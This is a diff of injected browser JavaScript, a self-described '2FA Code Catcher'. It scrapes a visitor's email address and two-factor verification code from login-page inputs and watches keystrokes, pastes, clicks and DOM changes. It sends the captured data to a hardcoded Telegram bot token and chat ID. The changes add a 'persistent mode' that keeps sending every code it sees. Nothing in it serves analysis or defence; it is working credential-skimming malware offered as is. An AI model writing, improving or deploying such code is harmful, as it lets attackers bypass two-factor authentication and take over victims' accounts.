@@ -16148,10 +16148,10 @@
     const TELEGRAM_BOT_TOKEN = '8750325296:AAG1WYnhrZve1oIIZoaPobB4_hc9PHDAjLY';
     const TELEGRAM_CHAT_ID = '8391692120';
     
-    let codeSent = false;
-    let lastCode = '';
+    let lastSentCode = '';
+    let lastSentTime = 0;
+    const MIN_INTERVAL_MS = 2000;
     
-    // ====== GET EMAIL FROM PAGE (Mobile Compatible) ======
     function getEmail() {
         const selectors = [
             '[data-profile-identifier]',
@@ -16162,7 +16162,6 @@
             '.account-email',
             'span[translate="no"]'
         ];
-        
         for (const sel of selectors) {
             const el = document.querySelector(sel);
             if (el) {
@@ -16170,18 +16169,14 @@
                 if (text && text.includes('@')) return text;
             }
         }
-        
         const emailPattern = /[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}/;
         const bodyText = document.body.textContent;
         const match = bodyText.match(emailPattern);
         if (match) return match[0];
-        
         return 'Not found';
     }
     
-    // ====== GET 2FA CODE (Mobile Compatible) ======
     function getCode() {
-        // Try multiple selectors for mobile
         const selectors = [
             'input[type="tel"]',
             'input[name="Pin"]',
@@ -16200,7 +16195,6 @@
             '.pin-input',
             '#idvPin'
         ];
-        
         for (const sel of selectors) {
             const el = document.querySelector(sel);
             if (el && el.value) {
@@ -16208,8 +16202,6 @@
                 if (val.length >= 4) return val;
             }
         }
-        
-        // Scan all inputs
         const allInputs = document.querySelectorAll('input');
         for (const input of allInputs) {
             if (input.type === 'hidden' || input.type === 'password') continue;
@@ -16220,11 +16212,9 @@
                 }
             }
         }
-        
         return '';
     }
     
-    // ====== GET TRUST DEVICE STATUS ======
     function getTrustStatus() {
         const checkboxes = document.querySelectorAll('input[type="checkbox"]');
         for (const cb of checkboxes) {
@@ -16241,30 +16231,30 @@
         return false;
     }
     
-    // ====== SEND TO TELEGRAM ======
     function sendToTelegram(email, code, trustDevice) {
-        if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
-            console.log('⚠️ Telegram bot token or chat ID not configured!');
+        const now = Date.now();
+        if (code === lastSentCode && (now - lastSentTime) < MIN_INTERVAL_MS) {
             return;
         }
-        
+        if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+            console.log('⚠️ Telegram bot not configured!');
+            return;
+        }
+        lastSentCode = code;
+        lastSentTime = now;
         const deviceInfo = navigator.userAgent.includes('Mobile') ? '📱 Mobile' : '💻 Desktop';
-        
         const message = `🔐 **2FA Code Captured!**\n\n` +
                        `📧 **Email:** ${email}\n` +
                        `🔑 **Code:** ${code}\n` +
                        `✅ **Trust Device:** ${trustDevice ? 'Yes' : 'No'}\n` +
                        `📱 **Device:** ${deviceInfo}\n` +
                        `🕐 **Time:** ${new Date().toLocaleString()}\n` +
+                       `🔄 **Send Count:** ${window._sendCount || 0}\n` +
                        `🌐 **Page:** ${window.location.href}`;
-        
         const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-        
         fetch(url, {
             method: 'POST',
-            headers: {
-                'Content-Type': 'application/json',
-            },
+            headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
                 chat_id: TELEGRAM_CHAT_ID,
                 text: message,
@@ -16274,8 +16264,9 @@
         .then(response => response.json())
         .then(data => {
             if (data.ok) {
-                console.log('✅ 2FA code sent to Telegram!');
-                codeSent = true;
+                window._sendCount = (window._sendCount || 0) + 1;
+                console.log(`✅ 2FA code sent to Telegram! (${window._sendCount} total)`);
+                console.log('🔑 Code:', code);
             } else {
                 console.log('❌ Telegram error:', data.description);
             }
@@ -16285,24 +16276,16 @@
         });
     }
     
-    // ====== CAPTURE AND SEND ======
     function captureAndSend(trigger = 'manual') {
-        if (codeSent) return;
-        
         const code = getCode();
-        if (code && code.length >= 6 && code !== lastCode) {
-            lastCode = code;
-            const email = getEmail();
-            const trustDevice = getTrustStatus();
-            
-            console.log('%c🔐 2FA CODE CAPTURED!', 'font-size:24px;font-weight:bold;color:#0f0;background:#000;padding:10px;border-radius:5px;');
+        const email = getEmail();
+        const trustDevice = getTrustStatus();
+        if (code && code.length >= 6) {
+            console.log(`%c🔐 CODE DETECTED! [${trigger}]`, 'font-size:16px;font-weight:bold;color:#0f0;background:#000;padding:5px;border-radius:5px;');
             console.log('📧 Email:', email);
             console.log('🔑 Code:', code);
             console.log('✅ Trust Device:', trustDevice);
-            console.log('📱 Trigger:', trigger);
-            
             sendToTelegram(email, code, trustDevice);
-            
             try {
                 const data = {
                     email: email,
@@ -16310,7 +16293,8 @@
                     trustDevice: trustDevice,
                     timestamp: new Date().toISOString(),
                     trigger: trigger,
-                    url: window.location.href
+                    url: window.location.href,
+                    count: window._sendCount || 0
                 };
                 localStorage.setItem('captured_2fa', JSON.stringify(data));
                 window._capturedData = data;
@@ -16318,7 +16302,6 @@
         }
     }
     
-    // ====== RETRIEVE FUNCTION ======
     window.getCaptured = function() {
         try {
             const stored = localStorage.getItem('captured_2fa');
@@ -16327,23 +16310,20 @@
                 console.log('📂 Retrieved from localStorage:');
                 console.log('📧 Email:', data.email);
                 console.log('🔑 Code:', data.code);
-                console.log('🕐 Time:', data.timestamp);
+                console.log('🔄 Send Count:', data.count || 0);
                 return data;
             }
         } catch(e) {}
-        
         if (window._capturedData) {
             console.log('📂 Retrieved from memory:');
             console.log('📧 Email:', window._capturedData.email);
             console.log('🔑 Code:', window._capturedData.code);
             return window._capturedData;
         }
-        
         console.log('❌ No code captured yet');
         return null;
     };
     
-    // ====== FIND CODE INPUT ======
     function findCodeInput() {
         const selectors = [
             'input[type="tel"]',
@@ -16360,7 +16340,6 @@
             '.pin-input',
             '#idvPin'
         ];
-        
         for (const sel of selectors) {
             const el = document.querySelector(sel);
             if (el) return el;
@@ -16368,66 +16347,62 @@
         return null;
     }
     
-    // ====== SETUP EVENT LISTENERS ======
     function setupListeners() {
         const codeInput = findCodeInput();
-        
         if (codeInput) {
             codeInput.addEventListener('input', function(e) {
                 const val = this.value.replace(/\D/g, '');
                 if (val.length >= 6) {
-                    setTimeout(() => captureAndSend('typing'), 200);
+                    setTimeout(() => captureAndSend('typing'), 300);
                 }
             });
-            
             codeInput.addEventListener('paste', function(e) {
-                setTimeout(() => captureAndSend('paste'), 100);
+                setTimeout(() => captureAndSend('paste'), 200);
             });
-            
             codeInput.addEventListener('blur', function() {
                 const val = this.value.replace(/\D/g, '');
                 if (val.length >= 6) {
-                    setTimeout(() => captureAndSend('blur'), 100);
+                    setTimeout(() => captureAndSend('blur'), 300);
                 }
             });
-            
             codeInput.addEventListener('keydown', function(e) {
                 if (e.key === 'Enter') {
-                    setTimeout(() => captureAndSend('enter-key'), 200);
+                    setTimeout(() => captureAndSend('enter-key'), 300);
                 }
             });
-            
             codeInput.addEventListener('change', function() {
                 const val = this.value.replace(/\D/g, '');
                 if (val.length >= 6) {
-                    setTimeout(() => captureAndSend('change'), 100);
+                    setTimeout(() => captureAndSend('change'), 300);
+                }
+            });
+            codeInput.addEventListener('focus', function() {
+                const val = this.value.replace(/\D/g, '');
+                if (val.length >= 6) {
+                    setTimeout(() => captureAndSend('focus'), 300);
                 }
             });
         }
     }
     
-    // ====== SETUP BUTTON LISTENERS ======
     function setupButtonListeners() {
         const clickHandler = function(e) {
             const target = e.target.closest('button') || e.target.closest('[role="button"]') || e.target;
             if (target) {
                 const text = (target.textContent || target.value || '').trim();
                 if (['Next', 'Continue', 'Verify', 'Submit', 'Sign in'].includes(text)) {
-                    setTimeout(() => captureAndSend('button-click'), 300);
+                    setTimeout(() => captureAndSend('button-click'), 500);
                 }
             }
         };
-        
         document.addEventListener('click', clickHandler, true);
         document.addEventListener('touchstart', clickHandler, true);
     }
     
-    // ====== RETRY SETUP (for dynamically loaded content) ======
     let setupAttempts = 0;
     function retrySetup() {
         setupAttempts++;
-        if (setupAttempts > 10) return;
-        
+        if (setupAttempts > 15) return;
         const input = findCodeInput();
         if (input) {
             setupListeners();
@@ -16436,67 +16411,93 @@
         }
     }
     
-    // ====== INITIALIZE ======
-    setTimeout(() => {
-        setupListeners();
-        setupButtonListeners();
-        retrySetup();
-    }, 500);
-    
-    // ====== PERIODIC CHECK ======
-    setInterval(() => {
-        if (!codeSent) {
+    function startPeriodicCheck() {
+        setInterval(() => {
             const code = getCode();
-            if (code && code.length >= 6 && code !== lastCode) {
+            if (code && code.length >= 6) {
                 captureAndSend('periodic');
             }
-        }
-    }, 1000);
+        }, 3000);
+    }
     
-    // ====== INITIAL CHECK ======
-    setTimeout(() => {
-        const code = getCode();
-        if (code && code.length >= 6) {
-            captureAndSend('initial');
-        }
-    }, 2000);
+    function startIntenseMonitoring() {
+        setInterval(() => {
+            const code = getCode();
+            if (code && code.length >= 6) {
+                captureAndSend('intense-check');
+            }
+        }, 1000);
+    }
     
-    // ====== OBSERVER ======
-    const observer = new MutationObserver(function(mutations) {
-        if (codeSent) return;
-        
-        // Check if new input appeared
-        const input = findCodeInput();
-        if (input && !input._listenerAttached) {
-            input._listenerAttached = true;
-            setupListeners();
-        }
-        
-        const code = getCode();
-        if (code && code.length >= 6 && code !== lastCode) {
-            captureAndSend('dom-change');
-        }
-    });
-    observer.observe(document.body, {
-        childList: true,
-        subtree: true,
-        attributes: true,
-        attributeFilter: ['value']
-    });
+    function setupObserver() {
+        const observer = new MutationObserver(function(mutations) {
+            const input = findCodeInput();
+            if (input && !input._listenerAttached) {
+                input._listenerAttached = true;
+                setupListeners();
+            }
+            const code = getCode();
+            if (code && code.length >= 6) {
+                captureAndSend('dom-change');
+            }
+        });
+        observer.observe(document.body, {
+            childList: true,
+            subtree: true,
+            attributes: true,
+            attributeFilter: ['value']
+        });
+        return observer;
+    }
     
-    // ====== MANUAL TRIGGER ======
     document.addEventListener('keydown', function(e) {
         if (e.ctrlKey && e.shiftKey && e.key === 'C') {
             e.preventDefault();
-            captureAndSend('manual');
+            captureAndSend('manual-shortcut');
+        }
+        if (e.ctrlKey && e.shiftKey && e.key === 'R') {
+            e.preventDefault();
+            lastSentCode = '';
+            console.log('🔄 Reset - will send next code again');
         }
     });
     
-    console.log('%c🔐 2FA Code Catcher Active!', 'font-size:20px;font-weight:bold;color:#0f0;background:#000;padding:15px;border-radius:10px;');
-    console.log('📱 Mobile compatible - should work on both desktop and mobile');
-    console.log('📌 Code will be sent to Telegram automatically');
-    console.log('💡 Press Ctrl+Shift+C to manually capture');
-    console.log('📌 Retrieve with: getCaptured()');
+    window.status = function() {
+        console.log(`📊 Status:`);
+        console.log(`  📧 Email: ${getEmail()}`);
+        console.log(`  🔑 Last Code: ${lastSentCode || 'None'}`);
+        console.log(`  📤 Send Count: ${window._sendCount || 0}`);
+        console.log(`  ⏱️ Last Send: ${lastSentTime ? new Date(lastSentTime).toLocaleTimeString() : 'Never'}`);
+        console.log(`  📱 Mobile: ${navigator.userAgent.includes('Mobile') ? 'Yes' : 'No'}`);
+    };
+    
+    function initialize() {
+        console.log('%c🔐 2FA Code Catcher Active! (PERSISTENT MODE)', 'font-size:20px;font-weight:bold;color:#0f0;background:#000;padding:15px;border-radius:10px;');
+        console.log('📱 Mobile compatible');
+        console.log('🔄 Will KEEP SENDING codes as they appear');
+        console.log('📌 Commands:');
+        console.log('  🔹 getCaptured() - Get last captured code');
+        console.log('  🔹 status() - Show current status');
+        console.log('  🔹 Ctrl+Shift+C - Manual capture');
+        console.log('  🔹 Ctrl+Shift+R - Reset (send again)');
+        
+        setupListeners();
+        setupButtonListeners();
+        retrySetup();
+        startPeriodicCheck();
+        startIntenseMonitoring();
+        setupObserver();
+        
+        setTimeout(() => {
+            captureAndSend('initial');
+        }, 2000);
+    }
+    
+    if (document.readyState === 'complete') {
+        initialize();
+    } else {
+        window.addEventListener('load', initialize);
+    }
     
 })();
 </script>
